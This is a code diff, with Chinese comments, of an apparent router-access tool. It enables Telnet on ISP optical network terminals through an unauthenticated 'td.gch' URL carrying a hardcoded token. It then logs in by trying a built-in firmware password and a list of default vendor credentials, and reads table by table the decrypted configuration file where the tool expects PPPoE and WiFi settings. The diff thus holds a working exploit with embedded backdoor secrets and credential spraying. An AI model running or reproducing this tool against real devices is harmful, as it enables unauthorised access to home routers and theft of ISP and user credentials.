@@ -42,6 +42,9 @@ TELNET_PW = ""   # 留空则只用你输入的密码尝试，或用 --telnet-pas
 CFG_ENC = "/userconfig/cfg/db_user_cfg.xml"
 CFG_DEC = "/tmp/debug-decry-cfg"
 PLACEHOLDER_PSK = "!@#$%12345"
+# H5-9 V32.AA1.04 / A1.05：telnet.gch 已移除，公开的 td.gch 入口可打开 LAN Telnet。
+H5_9_TD_TOKEN = "4409f6e309d769808f54c78dec95837e"
+H5_9_TELNET_PW = "J%e5rwmFZ"
 
 _logfh = None
 
@@ -214,8 +217,36 @@ def enable_telnet(ip, user, pw, open_browser=True, timeout=8):
         txt = re.sub(r"<[^>]+>", " ", body).strip()
         log("HTTP", "telnet.gch → %s" % (txt[:60] if txt else "空响应"))
     if missing:
-        log("HINT", "404 说明这不是九联/吉比特的 .gch 固件，本脚本的开启方式不适用")
+        log("HINT", "404 说明该固件的 telnet.gch 已移除；新机型可继续尝试兼容入口")
     return False
+
+
+def enable_telnet_h5_9(ip, timeout=8):
+    """H5-9 V32.AA1.04+ 的 td.gch 回退入口；返回 101 表示开关成功。"""
+    url = "http://%s/11=%s&cmd=1&td.gch" % (ip, H5_9_TD_TOKEN)
+    try:
+        body = http_get(url, timeout=timeout)
+    except Exception as e:
+        log("WARN", "H5-9 td.gch 开启失败: %s" % e)
+        return False
+    if re.search(r"<h2>\s*101\s*</h2>", body or "", re.I) or (body or "").strip() == "101":
+        log("HTTP", "td.gch → 101（H5-9 Telnet 已开启）")
+        return True
+    txt = re.sub(r"<[^>]+>", " ", body or "").strip()
+    log("WARN", "H5-9 td.gch 未返回成功: %s" % (txt[:80] if txt else "空响应"))
+    return False
+
+
+def wait_port(ip, port, timeout=4.0):
+    """等待服务真正开始监听，避免开关接口返回后立即探测的竞态。"""
+    deadline = time.time() + timeout
+    while True:
+        left = max(0.2, deadline - time.time())
+        if probe_port(ip, port, min(1.5, left)):
+            return True
+        if time.time() >= deadline:
+            return False
+        time.sleep(0.25)
 
 
 MARKERS = [
@@ -238,10 +269,13 @@ def fingerprint(ip):
             server = r.headers.get("Server", "-")
             body = _decode(r.read(), r.headers.get("Content-Type", ""))
         title = re.search(r"<title>([^<]*)</title>", body, re.I)
+        title_text = title.group(1).strip() if title else ""
         low = body.lower()
         hits = [name for key, name in MARKERS if key in low]
+        if title_text.upper().startswith("H5-9"):
+            hits.append("H5-9")
         log("DATA", "指纹 Server=%s  title=%s  特征=%s"
-            % (server, title.group(1) if title else "-", " / ".join(hits) or "未识别"))
+            % (server, title_text or "-", " / ".join(hits) or "未识别"))
         return hits
     except Exception as e:
         log("WARN", "指纹获取失败: %s" % e)
@@ -251,7 +285,10 @@ def fingerprint(ip):
 def suggest_from_fingerprint(hits, ip):
     """根据指纹给出下一步建议。"""
     text = " ".join(hits)
-    if "中兴工厂模式" in text or "中兴" in text:
+    if "H5-9" in text:
+        log("HINT", "H5-9 固件的 td.gch 兼容入口未打开 Telnet：")
+        log("HINT", "  可能是其他地区/固件版本，或运营商已封禁 Telnet；不要尝试 :8080 工厂模式")
+    elif "中兴工厂模式" in text or "中兴" in text:
         log("HINT", "该设备疑似中兴方案，试试工厂模式开 Telnet：")
         log("HINT", "  python3 -m ontkit zte -H %s -p 8080 --mode factory" % ip)
     elif "华为" in text:
@@ -409,37 +446,87 @@ class Telnet:
 
 # ─────────────────────────────── 配置解析 ───────────────────────────────
 class Cfg:
-    r"""解密后的配置库：整份只 cat 一次，本地按 <Tbl> 切表。
+    r"""解密后的配置库。
 
-    `sed -n '/<Tbl name="X"/,/<\/Tbl>/p'` 要求首尾标记分行；配置被压成单行时
-    整份文档会被当成一张表返回，PPPoE/WiFi 行就会串进 Web 账号里。
+    小配置整份 `cat` 一次、本地按 `<Tbl>` 切表；超过阈值的配置改为
+    在设备端用 `sed` 逐表读取，避开 H5-9 等机型的大文件 Telnet 截断。
     """
+
+    RAW_LIMIT = 256 * 1024
+    _NAME_RE = re.compile(r"^[A-Za-z_][A-Za-z_0-9.]*$")
 
     def __init__(self, tn, timeout=90):
         self.tn = tn
         self.timeout = timeout
         self._raw = None
+        self._expected = None
+        self._truncated = False
+        self._tables = {}
+
+    def _file_size(self):
+        if self._expected is None:
+            out = self.tn.run("wc -c %s" % CFG_DEC, timeout=min(self.timeout, 20))
+            m = re.search(r"(\d+)", out or "")
+            self._expected = int(m.group(1)) if m else 0
+        return self._expected
+
+    def _use_targeted_read(self):
+        return self._file_size() > self.RAW_LIMIT or self._truncated
 
     def raw(self):
         if self._raw is None:
-            expect = 0
-            m = re.search(r"(\d+)", self.tn.run("wc -c %s" % CFG_DEC, timeout=self.timeout))
-            if m:
-                expect = int(m.group(1))
-            self._raw = self.tn.run("cat %s" % CFG_DEC, timeout=self.timeout)
-            if expect and len(self._raw) < expect * 0.9:
-                log("WARN", "配置可能被截断（期望 %d 字节，实收 %d）" % (expect, len(self._raw)))
+            expect = self._file_size()
+            if expect > self.RAW_LIMIT:
+                log("INFO", "配置较大（%d 字节），改为设备端按表读取" % expect)
+                self._raw = ""
+                self._truncated = True
+            else:
+                out = self.tn.run("cat %s" % CFG_DEC, timeout=self.timeout)
+                self._raw = out or ""
+                if expect and len(self._raw) < expect * 0.9:
+                    self._truncated = True
+                    log("WARN", "配置可能被截断（期望 %d 字节，实收 %d），改用按表读取"
+                        % (expect, len(self._raw)))
         return self._raw
 
-    def table(self, name):
-        m = re.search(r'<Tbl name="%s"[^>]*>(.*?)</Tbl>' % re.escape(name), self.raw(), re.S)
+    @staticmethod
+    def _extract_table(name, xml):
+        m = re.search(r'<Tbl name="%s"[^>]*>(.*?)</Tbl>' % re.escape(name), xml or "", re.S)
         return m.group(1) if m else ""
+
+    def table(self, name):
+        if not name or not self._NAME_RE.fullmatch(name):
+            return ""
+        if self._use_targeted_read():
+            if name not in self._tables:
+                cmd = "sed -n '/<Tbl name=\"%s\"/,/<\\/Tbl>/p' %s" % (name, CFG_DEC)
+                out = self.tn.run(cmd, timeout=min(self.timeout, 20))
+                self._tables[name] = self._extract_table(name, out)
+            return self._tables[name]
+        xml = self.raw()
+        if self._truncated:
+            return self.table(name)
+        return self._extract_table(name, xml)
 
     def rows(self, name):
         return parse_rows(self.table(name))
 
     def scalar(self, key):
-        m = re.search(r'<DM name="%s" val="([^"]*)"' % re.escape(key), self.raw())
+        if not key or not self._NAME_RE.fullmatch(key):
+            return None
+        if self._use_targeted_read():
+            for text in self._tables.values():
+                m = re.search(r'<DM name="%s" val="([^"]*)"' % re.escape(key), text)
+                if m:
+                    return m.group(1)
+            cmd = "sed -n '/<DM name=\"%s\" /p' %s" % (key, CFG_DEC)
+            out = self.tn.run(cmd, timeout=min(self.timeout, 20))
+            m = re.search(r'<DM name="%s" val="([^"]*)"' % re.escape(key), out or "")
+            return m.group(1) if m else None
+        xml = self.raw()
+        if self._truncated:
+            return self.scalar(key)
+        m = re.search(r'<DM name="%s" val="([^"]*)"' % re.escape(key), xml)
         return m.group(1) if m else None
 
 
@@ -473,6 +560,7 @@ def crack_root(hashed, candidates):
 DEFAULT_CREDS = [
     ("useradmin", "useradmin"),        # 九联 UNG/UNP 系列实测默认值
     ("CMCCAdmin", "aDm8H%MdA"),
+    ("CMCCAdmin", H5_9_TELNET_PW),     # H5-9 V32.AA1.04+ 固件内置 Telnet 口令
     ("CMCCAdmin", "UM@Pon521"),
     ("telecomadmin", "nE7jA%5m"),
     ("root", "adminHW"),
@@ -984,26 +1072,49 @@ def main():
         log("INFO", "补全 URL: http://%s/usr=%s&psw=***&cmd=1&telnet.gch" % (ip, user))
         opened = enable_telnet(ip, user, pw, open_browser=not a.no_browser, timeout=a.timeout)
 
-        if not probe_port(ip, a.telnet_port, a.timeout):
+        h5_9_mode = False
+        telnet_ready = probe_port(ip, a.telnet_port, a.timeout)
+        if not telnet_ready and opened:
+            telnet_ready = wait_port(ip, a.telnet_port, timeout=min(4.0, max(1.5, a.timeout)))
+        fp_hits = None
+        if not telnet_ready:
+            log("INFO", "开始识别固件类型 …")
+            fp_hits = fingerprint(ip)
+            if any("H5-9" in h for h in fp_hits):
+                h5_9_mode = True
+                log("INFO", "H5-9 定制固件：telnet.gch 不可用，尝试 td.gch 兼容入口")
+                if enable_telnet_h5_9(ip, timeout=a.timeout):
+                    telnet_ready = wait_port(
+                        ip, a.telnet_port, timeout=min(5.0, max(2.0, a.timeout)))
+        elif not opened:
+            # 上次运行已把 Telnet 打开时，telnet.gch 仍会回 404；直接识别 H5-9。
+            fp_hits = fingerprint(ip)
+            if any("H5-9" in h for h in fp_hits):
+                h5_9_mode = True
+
+        if not telnet_ready:
             log("PROBE", "TCP %d/%s → closed" % (a.telnet_port, ip))
             log("WARN", "Telnet 端口未开放，无法继续")
             if not opened:
-                log("INFO", "开始识别固件类型 …")
-                suggest_from_fingerprint(fingerprint(ip), ip)
-                log("HINT", "该固件的 telnet 开启方式可能与本脚本不同")
+                suggest_from_fingerprint(fp_hits if fp_hits is not None else fingerprint(ip), ip)
+                log("HINT", "该固件的 Telnet 开启方式可能与本脚本不同")
             else:
                 log("HINT", "telnet.gch 已返回 Success 但端口未监听：确认设备没禁用 Telnet 服务")
             return 3
         log("PROBE", "TCP %d/%s → open" % (a.telnet_port, ip))
 
         # ── Telnet 登录：多账号多口令，逐级升级 ──
-        pairs = [(user, pw)]                                  # ① 你填的账号本人
+        pairs = []
+        if h5_9_mode:
+            pairs.append((TELNET_USER, H5_9_TELNET_PW))       # H5-9 固件内置口令优先
+        pairs.append((user, pw))                              # ① 你填的账号本人
         if a.telnet_user and a.telnet_user != user:
             pairs.append((a.telnet_user, pw))                 # ② CMCCAdmin + 同一口令
         if a.telnet_password:
             pairs.append((a.telnet_user, a.telnet_password))  # ③ 命令行指定
-        pairs += web_recon(ip, user, pw)                      # ④ Web 侧侦察
-        pairs += DEFAULT_CREDS                                # ⑤ 出厂默认组合
+        if not h5_9_mode:
+            pairs += web_recon(ip, user, pw)                  # ④ Web 侧侦察
+        pairs += DEFAULT_CREDS                                # ⑤ 出厂/机型默认组合
 
         tn = telnet_any(ip, pairs, port=a.telnet_port, timeout=a.timeout)
         if not tn:
